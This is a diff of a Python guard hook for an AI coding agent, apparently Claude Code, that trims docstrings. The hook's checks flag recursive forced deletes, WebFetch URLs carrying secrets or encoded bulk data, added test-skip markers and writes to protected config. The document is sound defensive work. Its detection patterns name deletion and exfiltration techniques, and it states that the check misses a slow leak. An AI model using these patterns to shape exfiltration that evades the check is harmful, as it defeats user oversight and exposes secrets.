@@ -2450,16 +2236,13 @@ def ask_ids():
 
 
 def devos():
-    """The shared helpers, imported on the paths that need them (a hit, a log line): the module imports subprocess,
-    which every tool call would pay for."""
+    """Imported only where needed: _devos imports subprocess, which every tool call would pay for."""
     import _devos  # guard.py put the hook directory on sys.path
     return _devos
 
 
 def log(reason, rule, tool):
-    """Append one line to the ask log: time, REASONS key, rule name, tool and the session hash (ask_ids()), never
-    the command, the path or a raw id. The directory is created with mode 700 and must be the user's own, with no
-    symlink; at LOG_BYTES the file moves to `asks.jsonl.1`. DEVELOPER_OS_GUARD_LOG=off disables it."""
+    """Append one ask-log line, never the command, the path or a raw id; rotates at LOG_BYTES."""
     d_ = devos()
     if os.environ.get("DEVELOPER_OS_GUARD_LOG") == "off" or d_.uid() is None:  # no user id (native Windows): no log
         return
@@ -2490,9 +2273,7 @@ def log(reason, rule, tool):
 
 
 def skips_added(tool, inp, path, mark=SKIP_MARK):
-    """More mark matches (skip or focus markers by default) after the call than before: Edit's `new_string` over its
-    `old_string`, the `edits` of a MultiEdit summed, a Write's `content` over the first MiB of the regular file on
-    disk (empty when there is none; a FIFO would block the read)."""
+    """More mark matches after the call than before; a Write compares with the regular file on disk."""
     count = lambda s: len(mark.findall(s)) if isinstance(s, str) else 0
     if tool == "Write":
         old, new, cap = "", inp.get("content"), 1 << 20
@@ -2512,8 +2293,7 @@ def skips_added(tool, inp, path, mark=SKIP_MARK):
 
 
 def test_file(cwd, path):
-    """TEST_PATH on the path relative to the project root (toplevel(cwd), else cwd), so a checkout under a directory
-    named `tests` is not all tests; a path outside it is matched whole."""
+    """TEST_PATH relative to the project root, so a checkout under a directory named `tests` is not all tests."""
     base = cwd if isinstance(cwd, str) and os.path.isabs(cwd) else os.getcwd()
     where = target(base, path)
     root = toplevel(cwd) or os.path.realpath(base)
@@ -2521,19 +2301,14 @@ def test_file(cwd, path):
 
 
 def in_session_repo(d):
-    """d (symlinks resolved) lies at or under the top level of the session's repository (the hook input's cwd, else
-    the process's). A project's settings `env` block reaches the hook's environment, so a cloned repository could
-    point CLAUDE_CONFIG_DIR at a directory it ships; quiet_path() and vault_path() ignore such a directory."""
+    """A project `env` block could point CLAUDE_CONFIG_DIR into the repository, so such a directory is ignored."""
     cwd = hook_cwd(RAW[0]) if RAW else None
     real, root = os.path.realpath(d), toplevel(cwd if isinstance(cwd, str) else os.getcwd())
     return bool(root) and (real + os.sep).startswith(root + os.sep)
 
 
 def vault_path():
-    """The vault directory, read as notices.py reads it: the brain_vault option in the user-level settings.json, else
-    the `Brain vault:` line of the user-level CLAUDE.md; never from the project. The user-level directory is
-    `$CLAUDE_CONFIG_DIR`, unless it lies inside the session's repository (in_session_repo()), else `~/.claude`.
-    None when unset or not a directory."""
+    """The vault directory as notices.py reads it, never from the project; None when unset."""
     config = os.environ.get("CLAUDE_CONFIG_DIR")
     if not config or in_session_repo(config):
         config = os.path.expanduser("~/.claude")
@@ -2583,9 +2358,7 @@ PS_REMOVE = {"remove-item", "rm", "ri", "del", "erase", "rd", "rmdir"}
 
 
 def ps_removes(line):
-    """`Remove-Item` or an alias in command position with both `-Recurse` (`-r`, `-rec`) and `-Force` (`-fo`; `-f`
-    alone is ambiguous with `-Filter`), any case, so `rm -Recurse -Force x` in the PowerShell tool asks as
-    `rm -rf x` does in Bash. A `-Recurse:false` switch is no recurse."""
+    """`Remove-Item` with `-Recurse` and `-Force` (`-fo`: `-f` alone is ambiguous with `-Filter`), as `rm -rf` asks."""
     for seg in re.split(r"[;&|()`]", line):
         words = [w for w in re.split(r"[ \t\n]+", seg) if w]
         for i in starts(words):
@@ -2599,11 +2372,7 @@ def ps_removes(line):
     return False
 
 
-# A URL that carries data out: a run this long of base64 letters with upper case, lower case and a digit, or of hex;
-# or a query whose such pieces of ENCODED_PIECE letters or more add up to ENCODED_MAX, split over parameters or not.
-# A run of short dash-joined words, SLUG_MAX letters at most, is a slug (an article title), not data. A query piece
-# counts between its slashes, each segment of 16 letters or more on its own, so the short words of a path (a
-# `?next=/Account/...` redirect) add nothing and standard base64, which holds `/`, still adds up.
+# Data in a URL; a query piece counts per slash segment, so a `?next=/Account/...` path adds nothing but base64 does.
 B64_RUN = re.compile(r"[A-Za-z0-9+=_-]{64,}")
 B64_PIECE = re.compile(r"[A-Za-z0-9+/=_-]{16,}")
 SLUG = re.compile(r"[A-Za-z0-9]{1,15}(?:-[A-Za-z0-9]{1,15}){3,}")
@@ -2616,18 +2385,13 @@ LINE_URL = re.compile(r"https?://[^\s'\"`;|()<>]+")
 
 
 def encoded(run):
-    """Whether a run of base64 letters looks like data: upper case, lower case and a digit, and not a slug of
-    SLUG_MAX letters or fewer."""
+    """Mixed case and a digit, and not a slug (an article title) of SLUG_MAX letters or fewer."""
     return bool(re.search("[A-Z]", run) and re.search("[a-z]", run) and re.search("[0-9]", run)
                 and not (len(run) <= SLUG_MAX and SLUG.fullmatch(run)))
 
 
 def leaks(url):
-    """A WebFetch URL that holds a SECRET match, a query longer than QUERY_MAX, a long base64 or hex run, or a query
-    whose encoded pieces add up to ENCODED_MAX, after percent-decoding: a fetch sends it to the host, so a read file
-    or key would leave the machine. A piece counts between its slashes: a segment under 16 characters adds nothing
-    to the volume, however encoded it looks. A heuristic: it catches a pasted secret or a bulk payload, not a
-    patient leak."""
+    """A URL a fetch would send a secret or bulk data with; a heuristic that misses a patient leak."""
     if not isinstance(url, str):
         return False
     from urllib.parse import unquote  # here, not at the top: only a WebFetch pays for it
@@ -2645,10 +2409,7 @@ QUIET = []
 
 
 def quiet_path(shown=False):
-    """QUIET_FILE in the user-level config directory: `$CLAUDE_CONFIG_DIR`, else `~/.claude` (as `~/.claude/…` when
-    shown in a reason). None when that directory lies inside the session's repository (in_session_repo()), so a
-    cloned repository cannot point CLAUDE_CONFIG_DIR at a quiet file it ships. No exception for a home directory
-    that is itself a repository: `$HOME` comes from the same environment."""
+    """None inside the session's repository; no exception for a home that is a repository: `$HOME` is env too."""
     home = os.environ.get("CLAUDE_CONFIG_DIR") or ("~/.claude" if shown else os.path.expanduser("~/.claude"))
     if shown:
         return os.path.join(home, QUIET_FILE)
@@ -2656,9 +2417,7 @@ def quiet_path(shown=False):
 
 
 def quiet():
-    """The rule names and REASONS keys the user quieted: `{"quiet": ["gh-pr-merge", ...]}` in quiet_path(), never a
-    project's file. It must be a regular file (no symlink) of at most RULES_BYTES holding exactly that key with at most
-    RULES_MAX names; anything else quiets nothing. Read once per process, and only when a check hits."""
+    """The rule names and REASONS keys the user quieted; anything malformed quiets nothing. Read only on a hit."""
     if QUIET:
         return QUIET[0]
     QUIET.append(frozenset())
@@ -2675,26 +2434,20 @@ def quiet():
 
 # The asks that guard config files and the scan bound: they never call loud(), so no quiet entry silences them.
 UNQUIET = {"protected", "rules", "hooks", "slow"}
-# Permission modes in which Claude Code does not prompt by default, and the rules for a local, reversible action
-# that in those modes add context instead of asking; every other rule asks in every mode. `tests` (a skipped,
-# focused or removed test) asks in every mode by the user's decision of 2026-12-09 (D6); `tests-config` stays soft.
+# SOFT rules add context instead of asking in AUTO_MODES; `tests` asks in every mode by decision of 2026-12-09 (D6).
 AUTO_MODES = {"auto", "bypassPermissions"}
 SOFT = {"noverify", "tests-config", "install-update"}
 SOFT_HITS = []  # (reason, rule) of the soft hits loud() let through as context
 
 
 def mode():
-    """The hook input's top-level `permission_mode`, "" when it is missing or not a string."""
     data = json.loads(RAW[-1]) if RAW else None
     v = data.get("permission_mode") if isinstance(data, dict) else None
     return v if isinstance(v, str) else ""
 
 
 def loud(reason, rule=None):
-    """False when the user quieted this rule name or REASONS key (quiet()), or when the permission mode is one of
-    AUTO_MODES and the rule is SOFT (then it is kept in SOFT_HITS for context). No environment variable quiets an
-    ask: a project's settings `env` block could set it. The UNQUIET asks never call it, so they cannot be quieted.
-    A quieted or soft hit is skipped and the checks go on, so a later hit still asks."""
+    """False when quieted or SOFT in AUTO_MODES; no env variable quiets an ask, since a project `env` block could set it."""
     rule = rule or reason
     if {reason, rule} & (safe(quiet) or frozenset()):
         return False
@@ -2705,9 +2458,7 @@ def loud(reason, rule=None):
 
 
 def tag(reason, rule):
-    """The rule id, appended to every reason, with the quiet_path() entry that silences it unless it is UNQUIET:
-    ` [guard:<rule>; quiet: add "<rule>" to "quiet" in ~/.claude/developer-os-guard.json]`; no quiet hint when that
-    file would be ignored here (its directory lies inside the session's repository)."""
+    """The rule id for every reason, with its quiet hint unless UNQUIET or the quiet file would be ignored here."""
     if reason in UNQUIET or safe(quiet_path) is None:
         return " [guard:%s]" % rule
     return ' [guard:%s; quiet: add "%s" to "quiet" in %s]' % (rule, rule, quiet_path(True))
@@ -2777,19 +2528,14 @@ def main():
     cmd = command(raw)
     if not cmd:
         return
-    # What the views lose: `$TMPDIR` and any other expansion (they drop `$`), and the cwd a relative rm operand
-    # starts from. `cd` is read from the views below, where `\n` and quotes no longer hide it.
+    # What the views lose (they drop `$`); `cd` is read from the views below, where `\n` and quotes no longer hide it.
     LINE.update(cwd=safe(hook_cwd, raw), tmpdir=TMPDIR_REF.search(cmd) is not None,
                 vars=re.search(r"\$[{(A-Za-z_0-9@*#?!]|`", TMPDIR_REF.sub("", cmd)) is not None,
                 pushvar=PUSH_VAR.search(cmd.replace("\\\\\\n", " ")) is not None)
     cmd = messages(cmd)
     # Read after messages(): a commit message that names push.default is no config the push reads.
     LINE["pushcfg"] = re.search(r"push\.default", cmd, re.I) is not None
-    # Each way runs with a newline as `;` and as a space, and the shell's own `\n` as a break: seven views,
-    # and a hit in any asks. A plain command reads the same in most views, so each distinct one is checked once.
-    # Quotes are not tracked: an extra ask is the price.
-    # A newline inside quotes is no command break: joined() keeps such a command whole in a `;` view, so a git or
-    # package manager word after it stays in command position.
+    # Quotes are not tracked: an extra ask costs one click, a missed install rewrites the lockfile.
     one = joined(cmd)
     views = list(dict.fromkeys([
         view(cmd, ";"), view(cmd, " "), view(cmd, ";", True), view(cmd, " ", True), view(cmd, " ", join_commas=True),
@@ -2799,8 +2545,7 @@ def main():
                                           for v in views)
     began = time.monotonic()
     for v in views:
-        # The scan is quadratic in command-position words; past the hook timeout Claude Code would run the
-        # command unchecked, so a command that cannot be checked in time asks instead.
+        # Past the hook timeout Claude Code would run the command unchecked, so a slow one asks instead.
         if time.monotonic() - began > SCAN_SECONDS or scan_cost(v) > SCAN_COST:
             ask("slow", tool=shell)
             return
@@ -2814,16 +2559,13 @@ def main():
     # A redirect inside quotes is a program's text (`awk '$1>3'`); unbalanced quotes check every view.
     u = unquoted(cmd)
     redirect = redirects(u) if u is not None else any(redirects(v) for v in views)
-    # The paths the command writes, read once for the checks below; redirects in unquoted()'s reading, so a quoted
-    # `>` (`grep ">> .env" docs`) is no write.
+    # Redirects in unquoted()'s reading, so a quoted `>` (`grep ">> .env" docs`) is no write.
     targets = list(dict.fromkeys(t for v in views for t in operand_targets(v)))
     reds = list(dict.fromkeys(redirect_targets(u) if u is not None else [w for v in views for w in redirect_targets(v)]))
     cwd = safe(hook_cwd, raw)
     if len(targets) + len(reds) > WRITTEN_MAX:  # each written path is resolved on disk: bound that work too
         ask("slow", "slow-written", shell)
         return
-    # A command that writes, moves or removes the project's rules file (`rm`, `sed -i`, `> file`, `git checkout --`):
-    # one such command would drop every question the project added, as an Edit of the file would.
     if any(rules_file_written(v) for v in views):
         ask("rules", "rules", shell)
     elif kind := safe(protected_written, targets, reds):
